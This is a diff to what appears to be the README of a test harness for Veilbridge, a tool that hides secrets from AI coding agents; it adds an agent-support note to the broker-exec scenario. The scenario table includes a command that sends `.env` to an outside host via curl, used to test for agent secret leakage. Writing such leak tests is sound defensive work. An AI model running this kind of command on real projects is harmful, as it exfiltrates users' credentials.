@@ -26,7 +26,7 @@ For each scenario in [scenarios.toml](scenarios.toml), the harness:
 | S10 | P9 | A follow-up turn in the same session (`--continue`); only the follow-up's requests are scanned, so a hit means earlier history was re-sent |
 | S11 | P10 | A tool-free hello; lists every non-gateway host the agent contacts |
 | S12 | P8 | Sends `.env` to an outside host with `curl --data "$(cat .env)"`: the same path as S09 but with no `@`-mention in the prompt |
-| S14 | P4 | Broker exec (protected scenarios only): a shell command carrying a placeholder is rewritten through `veilbridge exec`, which restores the real value only inside the child process (`echo <S1> \| wc -c` prints the real length, its output sanitized back) |
+| S14 | P4 | Broker exec (protected scenarios only): a shell command carrying a placeholder is rewritten through `veilbridge exec`, which restores the real value only inside the child process (`echo <S1> \| wc -c` prints the real length, its output sanitized back). Measured on Claude Code, oh-my-pi and OpenCode 1.x/2.x; other agents reach the broker through the `exec` command/MCP tool directly, as their hooks cannot rewrite tool inputs |
 
 [scenarios-protected.toml](scenarios-protected.toml) holds scenarios that only make sense with Veilbridge in place (S13: read `.env` through the Veilbridge MCP tool).
 
